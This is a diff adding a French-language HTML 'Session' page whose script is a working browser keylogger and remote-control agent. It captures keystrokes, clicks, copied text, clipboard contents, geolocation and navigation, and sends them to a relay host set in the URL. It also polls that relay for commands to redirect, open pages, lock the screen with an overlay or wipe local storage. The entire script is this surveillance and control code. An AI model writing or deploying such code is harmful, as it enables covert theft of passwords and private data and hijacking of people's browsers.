@@ -1,0 +1,227 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Session</title>
+<style>
+  html,body{margin:0;height:100%;background:#03050a;color:#e8eefc;font:13px/1.55 ui-sans-serif,system-ui,"Segoe UI",Roboto,sans-serif}
+  .wrap{max-width:520px;margin:0 auto;padding:26px 18px 60px}
+  h1{font-size:15px;margin:0 0 6px;letter-spacing:.05em}
+  p{color:#7d8bab;margin:6px 0}
+  code{font:12px ui-monospace,monospace;background:#0a0f1c;border:1px solid #1b2740;border-radius:6px;padding:1px 5px;word-break:break-all}
+  .row{display:flex;gap:8px;flex-wrap:wrap;margin-top:14px}
+  button{font:inherit;background:#1d4ed8;color:#fff;border:1px solid #2563eb;border-radius:8px;padding:7px 11px;cursor:pointer}
+  button.ghost{background:#0a0f1c;color:#bfdbfe;border-color:#1b2740}
+  .log{margin-top:16px;font:11px/1.55 ui-monospace,monospace;color:#7d8bab;border:1px solid #1b2740;border-radius:10px;padding:10px;max-height:210px;overflow:auto;background:#070c17}
+  .lock{position:fixed;inset:0;z-index:9999;background:#02040a;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:14px;text-align:center;padding:24px;cursor:pointer}
+  .lock h2{font-size:22px;margin:0;color:#f87171;letter-spacing:.07em}
+  .lock small{color:#7d8bab;font:11px ui-monospace,monospace}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>Session ouverte</h1>
+  <p id="status">Connexion au relais…</p>
+  <p>Identifiant: <code id="sidLbl">—</code></p>
+  <div class="row">
+    <button class="ghost" id="pauseBtn">Suspendre</button>
+    <button class="ghost" id="geoBtn">Position</button>
+  </div>
+  <div class="log" id="log"></div>
+</div>
+<script>
+(function () {
+  "use strict";
+  var $ = function (id) { return document.getElementById(id); };
+  var qs = new URLSearchParams(location.search);
+  var RELAY = (qs.get("relay") || "").replace(/\/+$/, "");
+  var KEY = qs.get("key") || "";
+  var sid = localStorage.getItem("kp_sid") || (Date.now().toString(36) + Math.random().toString(36).slice(2, 8));
+  localStorage.setItem("kp_sid", sid);
+
+  var paused = false, queue = [], buffer = "", titleSeen = document.title, lastUrl = location.href;
+
+  function log(msg) {
+    var d = document.createElement("div");
+    d.textContent = new Date().toLocaleTimeString() + "  " + msg;
+    $("log").appendChild(d);
+    $("log").scrollTop = $("log").scrollHeight;
+  }
+
+  function endpoint(path) {
+    return RELAY + "/_kp/bus" + path + (KEY ? (path.indexOf("?") === -1 ? "?" : "&") + "key=" + encodeURIComponent(KEY) : "");
+  }
+
+  function flush() {
+    if (buffer.length > 1) { queue.push({ kind: "keys", text: buffer }); buffer = ""; }
+    if (paused) return;
+    while (queue.length) {
+      var ev = queue.shift();
+      fetch(endpoint("/report"), {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify(Object.assign({ sid: sid }, ev)),
+        keepalive: true
+      }).catch(function () { queue.push(ev); });
+    }
+  }
+  function send(ev) {
+    queue.push(ev);
+    if (queue.length > 60) queue.splice(0, queue.length - 60);
+  }
+
+  if (!RELAY) {
+    $("status").textContent = "Relais manquant — ouvre ce lien depuis la console.";
+    return;
+  }
+  $("sidLbl").textContent = sid;
+
+  function deviceName() {
+    var ua = navigator.userAgent;
+    if (/CrOS/.test(ua)) return "Chromebook";
+    if (/Windows/.test(ua)) return "Windows";
+    if (/Android/.test(ua)) return "Android";
+    if (/Macintosh/.test(ua)) return "Mac";
+    if (/iPhone|iPad/.test(ua)) return "iOS";
+    if (/Linux/.test(ua)) return "Linux";
+    return "Appareil";
+  }
+
+  async function register() {
+    try {
+      await fetch(endpoint("/report"), {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify({ sid: sid, kind: "session", name: deviceName(), ua: navigator.userAgent, platform: navigator.platform || "" })
+      });
+      $("status").textContent = "Connecté ✓";
+      send({ kind: "info", text: "agent connecté" });
+    } catch (e) {
+      $("status").textContent = "Relais injoignable — nouvelle tentative…";
+      setTimeout(register, 5000);
+    }
+  }
+
+  document.addEventListener("keydown", function (e) {
+    if (["Shift", "Control", "Alt", "Meta"].indexOf(e.key) !== -1) return;
+    if (e.key === "Enter") buffer += "\n";
+    else if (e.key === "Backspace") buffer += "⌫";
+    else if (e.key === "Tab") buffer += "⇥";
+    else if (e.key.length === 1) buffer += e.key;
+    else return;
+  });
+  setInterval(flush, 4000);
+
+  document.addEventListener("click", function (e) {
+    var el = e.target;
+    var label = (el.innerText || el.value || el.getAttribute("aria-label") || el.tagName || "").trim().slice(0, 90);
+    send({ kind: "click", text: label, sel: el.tagName ? el.tagName.toLowerCase() + (el.id ? "#" + el.id : "") : "" });
+    flush();
+  }, true);
+
+  document.addEventListener("copy", function () {
+    var sel = String(window.getSelection() || "").slice(0, 300);
+    if (sel) send({ kind: "copy", text: sel });
+  });
+
+  document.addEventListener("visibilitychange", function () {
+    send({ kind: "info", text: document.hidden ? "onglet masqué" : "onglet actif" });
+  });
+
+  window.addEventListener("beforeunload", function () {
+    send({ kind: "info", text: "onglet fermé" });
+    flush();
+  });
+
+  setInterval(function () {
+    if (document.title !== titleSeen) { titleSeen = document.title; send({ kind: "title", text: titleSeen }); }
+    if (location.href !== lastUrl) { lastUrl = location.href; send({ kind: "nav", url: location.href }); }
+    send({ kind: "info", text: "heartbeat" });
+    flush();
+  }, 15000);
+
+  /* commandes */
+  function overlay(text) {
+    var d = document.createElement("div");
+    d.className = "lock";
+    d.innerHTML = '<h2>' + String(text).replace(/[<>&]/g, "") + '</h2><small>trois clics pour fermer</small>';
+    var taps = 0;
+    d.addEventListener("click", function () { if (++taps >= 3) d.remove(); });
+    document.body.appendChild(d);
+  }
+
+  function beep() {
+    try {
+      var ac = new (window.AudioContext || window.webkitAudioContext)();
+      var o = ac.createOscillator(), g = ac.createGain();
+      o.type = "square"; o.frequency.value = 880; g.gain.value = 0.08;
+      o.connect(g); g.connect(ac.destination); o.start();
+      setTimeout(function () { o.stop(); ac.close(); }, 420);
+    } catch (e) {}
+  }
+
+  function speak(t) {
+    try { var u = new SpeechSynthesisUtterance(t || "Message"); u.lang = "fr-FR"; speechSynthesis.speak(u); } catch (e) {}
+  }
+
+  async function run(cmd, arg) {
+    send({ kind: "cmd", cmd: cmd, arg: arg });
+    try {
+      if (cmd === "notify") overlay("🔔 " + (arg || "Message"));
+      else if (cmd === "open") window.open(arg, "_blank", "noopener");
+      else if (cmd === "redir") location.href = arg;
+      else if (cmd === "lock") overlay("🔒 VERROUILLÉ");
+      else if (cmd === "beep") beep();
+      else if (cmd === "vibrate") { if (navigator.vibrate) navigator.vibrate([200, 100, 200, 100, 400]); }
+      else if (cmd === "fullscreen") { if (document.documentElement.requestFullscreen) document.documentElement.requestFullscreen().catch(function () {}); }
+      else if (cmd === "reload") location.reload();
+      else if (cmd === "clipboard") {
+        try { send({ kind: "clipboard", text: await navigator.clipboard.readText() }); }
+        catch (e) { send({ kind: "result", text: "presse-papiers refusé: " + e.message }); }
+      }
+      else if (cmd === "speak") speak(arg);
+      else if (cmd === "blur") {
+        document.documentElement.style.filter = "blur(14px)";
+        setTimeout(function () { document.documentElement.style.filter = ""; }, 4000);
+      }
+      else if (cmd === "wipe") {
+        localStorage.clear(); sessionStorage.clear();
+        send({ kind: "result", text: "stockage local effacé" });
+      }
+      else if (cmd === "geo") {
+        if (navigator.geolocation) {
+          navigator.geolocation.getCurrentPosition(function (p) {
+            send({ kind: "geo", text: p.coords.latitude + ", " + p.coords.longitude + " ±" + Math.round(p.coords.accuracy) + "m" });
+          }, function (e) { send({ kind: "result", text: "géoloc refusée: " + e.message }); });
+        }
+      }
+      send({ kind: "result", text: "exécuté: " + cmd });
+    } catch (e) {
+      send({ kind: "result", text: "échec " + cmd + ": " + e.message });
+    }
+    flush();
+  }
+
+  async function poll() {
+    try {
+      var r = await fetch(endpoint("/cmds?sid=" + encodeURIComponent(sid)));
+      var d = await r.json();
+      (d.cmds || []).forEach(function (c) { run(c.cmd, c.arg); });
+    } catch (e) {}
+  }
+
+  $("pauseBtn").addEventListener("click", function () {
+    paused = !paused;
+    $("pauseBtn").textContent = paused ? "Reprendre" : "Suspendre";
+    log(paused ? "envoi suspendu" : "envoi repris");
+  });
+  $("geoBtn").addEventListener("click", function () { run("geo"); });
+
+  register();
+  setInterval(register, 60000);
+  setInterval(poll, 4000);
+})();
+</script>
+</body>
+</html>
